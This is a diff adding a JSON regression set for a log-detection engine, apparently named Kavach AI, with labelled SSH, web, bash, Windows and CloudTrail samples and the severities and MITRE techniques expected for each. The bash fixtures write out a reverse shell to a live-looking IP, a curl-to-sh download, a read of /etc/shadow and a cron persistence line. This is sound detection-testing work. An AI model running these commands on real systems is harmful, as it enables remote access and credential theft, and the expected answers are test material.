@@ -1,0 +1,144 @@
+{
+  "version": 1,
+  "description": "Labeled regression set for Kavach AI's deterministic detection engine. Each case lists expected incident count, exact severity and required MITRE techniques.",
+  "cases": [
+    {
+      "id": "benign-single-host",
+      "description": "Normal SSH logins, 200 web traffic and routine admin commands produce zero incidents.",
+      "files": [
+        {"name": "ssh.log", "path": "samples/benign/ssh.log"},
+        {"name": "access.log", "path": "samples/benign/access.log"},
+        {"name": "bash_history", "path": "samples/benign/bash_history"}
+      ],
+      "expected": {"incidents": 0, "severity": null, "techniques_include": []}
+    },
+    {
+      "id": "ssh-brute-force",
+      "description": "Six failed SSH logins from one IP within minutes.",
+      "logs": "Jul 12 10:00:01 web-01 sshd[1]: Failed password for root from 198.51.100.10 port 40001 ssh2\nJul 12 10:00:11 web-01 sshd[2]: Failed password for root from 198.51.100.10 port 40002 ssh2\nJul 12 10:00:21 web-01 sshd[3]: Failed password for admin from 198.51.100.10 port 40003 ssh2\nJul 12 10:00:31 web-01 sshd[4]: Failed password for admin from 198.51.100.10 port 40004 ssh2\nJul 12 10:00:41 web-01 sshd[5]: Failed password for deploy from 198.51.100.10 port 40005 ssh2\nJul 12 10:00:51 web-01 sshd[6]: Failed password for deploy from 198.51.100.10 port 40006 ssh2",
+      "format": "ssh",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1110.001"]}
+    },
+    {
+      "id": "ssh-compromise",
+      "description": "Brute force followed by a successful login is escalated to Critical (valid accounts).",
+      "files": [
+        {"name": "ssh.log", "path": "samples/attack/ssh.log"}
+      ],
+      "expected": {"incidents": 1, "severity": "Critical", "techniques_include": ["T1110.001", "T1078"]}
+    },
+    {
+      "id": "web-recon",
+      "description": "Automated 404 scanning across many paths.",
+      "logs": "198.51.100.20 - - [12/Jul/2026:10:00:01 +0000] \"GET /one HTTP/1.1\" 404 100 \"-\" \"scanner\"\n198.51.100.20 - - [12/Jul/2026:10:00:02 +0000] \"GET /two HTTP/1.1\" 404 100 \"-\" \"scanner\"\n198.51.100.20 - - [12/Jul/2026:10:00:03 +0000] \"GET /three HTTP/1.1\" 404 100 \"-\" \"scanner\"\n198.51.100.20 - - [12/Jul/2026:10:00:04 +0000] \"GET /four HTTP/1.1\" 404 100 \"-\" \"scanner\"\n198.51.100.20 - - [12/Jul/2026:10:00:05 +0000] \"GET /five HTTP/1.1\" 404 100 \"-\" \"scanner\"\n198.51.100.20 - - [12/Jul/2026:10:00:06 +0000] \"GET /six HTTP/1.1\" 404 100 \"-\" \"scanner\"",
+      "format": "web",
+      "expected": {"incidents": 1, "severity": "Medium", "techniques_include": ["T1595.002"]}
+    },
+    {
+      "id": "web-secret-probe",
+      "description": "Single request for .env is a High severity credential-access attempt.",
+      "logs": "198.51.100.21 - - [12/Jul/2026:10:00:01 +0000] \"GET /.env HTTP/1.1\" 404 100 \"-\" \"curl/8.0\"",
+      "format": "web",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1552.001"]}
+    },
+    {
+      "id": "web-rce-attempt",
+      "description": "Command injection attempt in query string.",
+      "logs": "198.51.100.22 - - [12/07/2026:10:00:01 +0000] \"GET /index.php?cmd=whoami HTTP/1.1\" 200 120 \"-\" \"python-requests/2.31\"",
+      "format": "web",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1190"]}
+    },
+    {
+      "id": "reverse-shell",
+      "description": "Bash reverse shell command is Critical.",
+      "logs": "bash -i >& /dev/tcp/185.220.101.45/4444 0>&1",
+      "format": "bash",
+      "expected": {"incidents": 1, "severity": "Critical", "techniques_include": ["T1059.004"]}
+    },
+    {
+      "id": "download-execute",
+      "description": "curl piped to sh is a High severity ingress-tool-transfer pattern.",
+      "logs": "curl -s http://185.220.101.45/install.sh | sh",
+      "format": "bash",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1105"]}
+    },
+    {
+      "id": "credential-dump",
+      "description": "Reading /etc/shadow maps to OS Credential Dumping.",
+      "logs": "cat /etc/shadow",
+      "format": "bash",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1003"]}
+    },
+    {
+      "id": "persistence",
+      "description": "Adding an @reboot cron entry is Medium persistence.",
+      "logs": "crontab -e && echo '@reboot /usr/local/bin/healthcheck' >> /etc/cron.d/healthcheck",
+      "format": "bash",
+      "expected": {"incidents": 1, "severity": "Medium", "techniques_include": ["T1053.003"]}
+    },
+    {
+      "id": "prompt-injection",
+      "description": "Injected instructions in commands must not suppress detection.",
+      "files": [
+        {"name": "bash_history", "path": "samples/attack/prompt_injection_history"}
+      ],
+      "expected": {"incidents": 1, "severity": "Critical", "techniques_include": ["T1059.004"]}
+    },
+    {
+      "id": "json-bruteforce-aliases",
+      "description": "JSON logs using alternate field names (login_failed, src_ip, user).",
+      "json": [
+        {"ts": "2026-07-12T10:00:01Z", "src_ip": "198.51.100.30", "event": "login_failed", "user": "root"},
+        {"ts": "2026-07-12T10:00:11Z", "src_ip": "198.51.100.30", "event": "login_failed", "user": "root"},
+        {"ts": "2026-07-12T10:00:21Z", "src_ip": "198.51.100.30", "event": "login_failed", "user": "admin"},
+        {"ts": "2026-07-12T10:00:31Z", "src_ip": "198.51.100.30", "event": "login_failed", "user": "admin"},
+        {"ts": "2026-07-12T10:00:41Z", "src_ip": "198.51.100.30", "event": "login_failed", "user": "root"},
+        {"ts": "2026-07-12T10:00:51Z", "src_ip": "198.51.100.30", "event": "login_failed", "user": "root"}
+      ],
+      "format": "json",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1110.001"]}
+    },
+    {
+      "id": "windows-bruteforce",
+      "description": "Six Windows Event ID 4625 failed logons from one IP produce a High brute-force incident.",
+      "json": [
+        {"EventID": 4625, "TimeCreated": "2026-07-12T10:00:01Z", "IpAddress": "198.51.100.70", "TargetUserName": "administrator", "Computer": "WIN-DC01"},
+        {"EventID": 4625, "TimeCreated": "2026-07-12T10:00:11Z", "IpAddress": "198.51.100.70", "TargetUserName": "administrator", "Computer": "WIN-DC01"},
+        {"EventID": 4625, "TimeCreated": "2026-07-12T10:00:21Z", "IpAddress": "198.51.100.70", "TargetUserName": "administrator", "Computer": "WIN-DC01"},
+        {"EventID": 4625, "TimeCreated": "2026-07-12T10:00:31Z", "IpAddress": "198.51.100.70", "TargetUserName": "administrator", "Computer": "WIN-DC01"},
+        {"EventID": 4625, "TimeCreated": "2026-07-12T10:00:41Z", "IpAddress": "198.51.100.70", "TargetUserName": "administrator", "Computer": "WIN-DC01"},
+        {"EventID": 4625, "TimeCreated": "2026-07-12T10:00:51Z", "IpAddress": "198.51.100.70", "TargetUserName": "administrator", "Computer": "WIN-DC01"}
+      ],
+      "format": "json",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1110.001"]}
+    },
+    {
+      "id": "windows-powershell-encoded",
+      "description": "Windows process creation (Event ID 4688) with an encoded PowerShell command is High severity.",
+      "json": [
+        {"EventID": 4688, "TimeCreated": "2026-07-12T10:05:00Z", "IpAddress": "198.51.100.71", "TargetUserName": "deploy", "Computer": "WIN-APP01",
+         "CommandLine": "powershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ=="}
+      ],
+      "format": "json",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1059.001"]}
+    },
+    {
+      "id": "cloudtrail-access-key-creation",
+      "description": "AWS CloudTrail CreateAccessKey is flagged as cloud identity persistence.",
+      "json": [
+        {"eventTime": "2026-07-12T10:10:00Z", "eventSource": "iam.amazonaws.com", "eventName": "CreateAccessKey",
+         "sourceIPAddress": "198.51.100.72", "awsRegion": "ap-south-1", "recipientAccountId": "123456789012",
+         "userIdentity": {"type": "IAMUser", "userName": "deploy", "arn": "arn:aws:iam::123456789012:user/deploy"}}
+      ],
+      "format": "json",
+      "expected": {"incidents": 1, "severity": "High", "techniques_include": ["T1098"]}
+    },
+    {
+      "id": "two-attackers-two-incidents",
+      "description": "Independent brute-force sources produce separate incidents.",
+      "logs": "Jul 12 10:00:01 web-01 sshd[1]: Failed password for root from 198.51.100.40 port 40001 ssh2\nJul 12 10:00:02 web-01 sshd[2]: Failed password for root from 198.51.100.40 port 40002 ssh2\nJul 12 10:00:03 web-01 sshd[3]: Failed password for root from 198.51.100.40 port 40003 ssh2\nJul 12 10:00:04 web-01 sshd[4]: Failed password for root from 198.51.100.40 port 40004 ssh2\nJul 12 10:00:05 web-01 sshd[5]: Failed password for root from 198.51.100.40 port 40005 ssh2\nJul 12 10:00:06 web-01 sshd[6]: Failed password for admin from 198.51.100.41 port 40006 ssh2\nJul 12 10:00:07 web-01 sshd[7]: Failed password for admin from 198.51.100.41 port 40007 ssh2\nJul 12 10:00:08 web-01 sshd[8]: Failed password for admin from 198.51.100.41 port 40008 ssh2\nJul 12 10:00:09 web-01 sshd[9]: Failed password for admin from 198.51.100.41 port 40009 ssh2\nJul 12 10:00:10 web-01 sshd[10]: Failed password for admin from 198.51.100.41 port 40010 ssh2",
+      "format": "ssh",
+      "expected": {"incidents": 2, "severity": "High", "techniques_include": ["T1110.001"]}
+    }
+  ]
+}
